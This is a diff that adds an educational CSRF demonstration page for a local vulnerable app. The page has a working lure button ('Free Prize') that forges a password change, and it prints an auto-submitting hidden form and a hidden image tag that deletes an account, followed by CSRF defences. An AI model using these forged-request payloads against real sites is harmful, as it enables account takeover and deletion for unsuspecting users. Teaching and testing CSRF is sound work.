@@ -1,0 +1,228 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>CSRF Attack Demo</title>
+    <style>
+        body {
+            font-family: Arial, sans-serif;
+            background: linear-gradient(135deg, #ff6b6b 0%, #ee5a6f 100%);
+            padding: 20px;
+        }
+        .container {
+            max-width: 800px;
+            margin: 0 auto;
+            background: white;
+            padding: 2rem;
+            border-radius: 10px;
+            box-shadow: 0 10px 30px rgba(0,0,0,0.3);
+        }
+        h1 {
+            color: #ff6b6b;
+            text-align: center;
+        }
+        .warning {
+            background: #fff3cd;
+            border: 2px solid #ffc107;
+            padding: 1rem;
+            border-radius: 5px;
+            margin: 1rem 0;
+        }
+        .explanation {
+            background: #f8f9fa;
+            padding: 1rem;
+            border-radius: 5px;
+            margin: 1rem 0;
+        }
+        .demo-button {
+            background: #dc3545;
+            color: white;
+            padding: 15px 30px;
+            border: none;
+            border-radius: 5px;
+            cursor: pointer;
+            font-size: 16px;
+            display: block;
+            margin: 20px auto;
+            font-weight: bold;
+        }
+        code {
+            background: #e9ecef;
+            padding: 2px 6px;
+            border-radius: 3px;
+            font-family: 'Courier New', monospace;
+            display: block;
+            margin: 10px 0;
+            padding: 10px;
+            overflow-x: auto;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <h1>🎯 CSRF Attack Demonstration</h1>
+        
+        <div class="warning">
+            <strong>⚠️ WARNING:</strong> This is an educational demonstration of a CSRF attack. 
+            This should NEVER be used maliciously. For learning purposes only.
+        </div>
+
+        <div class="explanation">
+            <h2>What is CSRF?</h2>
+            <p>Cross-Site Request Forgery (CSRF) is an attack that forces an authenticated user to execute 
+            unwanted actions on a web application. The attack works because the browser automatically 
+            includes credentials (cookies, session tokens) with every request to a site.</p>
+            
+            <h3>How it Works:</h3>
+            <ol>
+                <li>User logs into a vulnerable site (e.g., http://localhost:3000)</li>
+                <li>User visits an attacker's malicious page (this page)</li>
+                <li>The malicious page sends a forged request to the vulnerable site</li>
+                <li>The browser includes the user's credentials automatically</li>
+                <li>The vulnerable site accepts the request thinking it's legitimate</li>
+            </ol>
+        </div>
+
+        <h2>Demonstration</h2>
+        <p>This demo will attempt to change your password on the vulnerable app WITHOUT your explicit consent.</p>
+        
+        <button class="demo-button" onclick="performCSRFAttack()">
+            🎁 Click for Free Prize! (CSRF Attack)
+        </button>
+
+        <div id="result"></div>
+
+        <div class="explanation">
+            <h2>Attack Code</h2>
+            <p>Here's what happens when you click the button:</p>
+            <code>
+fetch('http://localhost:3000/api/change-password', {<br>
+&nbsp;&nbsp;method: 'POST',<br>
+&nbsp;&nbsp;headers: { 'Content-Type': 'application/json' },<br>
+&nbsp;&nbsp;credentials: 'include',<br>
+&nbsp;&nbsp;body: JSON.stringify({<br>
+&nbsp;&nbsp;&nbsp;&nbsp;currentPassword: 'admin123',<br>
+&nbsp;&nbsp;&nbsp;&nbsp;newPassword: 'HACKED123'<br>
+&nbsp;&nbsp;})<br>
+});
+            </code>
+        </div>
+
+        <div class="explanation">
+            <h2>Alternative CSRF Attack Methods</h2>
+            
+            <h3>1. Auto-submitting Form (works even with different origins):</h3>
+            <code>
+&lt;form id="csrf-form" action="http://localhost:3000/api/change-password" method="POST"&gt;<br>
+&nbsp;&nbsp;&lt;input type="hidden" name="currentPassword" value="admin123"&gt;<br>
+&nbsp;&nbsp;&lt;input type="hidden" name="newPassword" value="HACKED123"&gt;<br>
+&lt;/form&gt;<br>
+&lt;script&gt;document.getElementById('csrf-form').submit();&lt;/script&gt;
+            </code>
+
+            <h3>2. Image Tag Attack:</h3>
+            <code>
+&lt;img src="http://localhost:3000/api/delete-account?confirm=yes" style="display:none"&gt;
+            </code>
+        </div>
+
+        <div class="explanation">
+            <h2>How to Test for CSRF</h2>
+            <ol>
+                <li>Login to the vulnerable application</li>
+                <li>Open this attack page in a new tab</li>
+                <li>Click the "attack" button</li>
+                <li>If the action succeeds without a CSRF token, the site is vulnerable</li>
+            </ol>
+            
+            <h3>Protection Against CSRF:</h3>
+            <ul>
+                <li><strong>CSRF Tokens:</strong> Include a unique, unpredictable token in each form</li>
+                <li><strong>SameSite Cookies:</strong> Set cookies with SameSite=Strict or SameSite=Lax</li>
+                <li><strong>Double Submit Cookies:</strong> Send token in both cookie and request parameter</li>
+                <li><strong>Custom Headers:</strong> Require custom headers (e.g., X-Requested-With)</li>
+                <li><strong>Referer Validation:</strong> Check the Referer header (not foolproof)</li>
+            </ul>
+        </div>
+
+        <div class="warning">
+            <h3>Mitigation Implementation:</h3>
+            <p><strong>Backend (Node.js/Express):</strong></p>
+            <code>
+// Install: npm install csurf<br>
+const csrf = require('csurf');<br>
+const csrfProtection = csrf({ cookie: true });<br>
+<br>
+app.post('/api/change-password', csrfProtection, (req, res) => {<br>
+&nbsp;&nbsp;// Process password change<br>
+});
+            </code>
+            
+            <p><strong>Frontend (HTML):</strong></p>
+            <code>
+&lt;form method="POST" action="/api/change-password"&gt;<br>
+&nbsp;&nbsp;&lt;input type="hidden" name="_csrf" value="&lt;%= csrfToken %&gt;"&gt;<br>
+&nbsp;&nbsp;&lt;!-- other form fields --&gt;<br>
+&lt;/form&gt;
+            </code>
+        </div>
+    </div>
+
+    <script>
+        function performCSRFAttack() {
+            const resultDiv = document.getElementById('result');
+            resultDiv.innerHTML = '<div style="background: #fff3cd; padding: 1rem; border-radius: 5px; margin-top: 1rem;">Attempting CSRF attack...</div>';
+
+            fetch('http://localhost:3000/api/change-password', {
+                method: 'POST',
+                headers: {
+                    'Content-Type': 'application/json',
+                },
+                credentials: 'include', // Include cookies
+                body: JSON.stringify({
+                    currentPassword: 'admin123',
+                    newPassword: 'HACKED123'
+                })
+            })
+            .then(response => response.json())
+            .then(data => {
+                if (data.success) {
+                    resultDiv.innerHTML = `
+                        <div style="background: #f8d7da; color: #721c24; padding: 1rem; border-radius: 5px; margin-top: 1rem;">
+                            <h3>⚠️ CSRF Attack Successful!</h3>
+                            <p>The password was changed without proper CSRF protection!</p>
+                            <p><strong>This demonstrates the vulnerability.</strong></p>
+                        </div>
+                    `;
+                } else {
+                    resultDiv.innerHTML = `
+                        <div style="background: #d1ecf1; color: #0c5460; padding: 1rem; border-radius: 5px; margin-top: 1rem;">
+                            <h3>ℹ️ Attack Status</h3>
+                            <p>${data.message}</p>
+                            <p>Note: The attack may fail due to CORS policies in modern browsers, 
+                            but the vulnerability still exists. A real attacker would use form submission 
+                            or other techniques that bypass CORS.</p>
+                        </div>
+                    `;
+                }
+            })
+            .catch(error => {
+                resultDiv.innerHTML = `
+                    <div style="background: #d1ecf1; color: #0c5460; padding: 1rem; border-radius: 5px; margin-top: 1rem;">
+                        <h3>ℹ️ CORS Blocked (Expected)</h3>
+                        <p>Modern browsers block cross-origin requests by default (CORS policy).</p>
+                        <p><strong>However, CSRF can still work using:</strong></p>
+                        <ul>
+                            <li>Form submission (POST requests)</li>
+                            <li>Image tags for GET requests</li>
+                            <li>Other techniques that don't trigger CORS preflight</li>
+                        </ul>
+                        <p><strong>Error:</strong> ${error.message}</p>
+                    </div>
+                `;
+            });
+        }
+    </script>
+</body>
+</html>
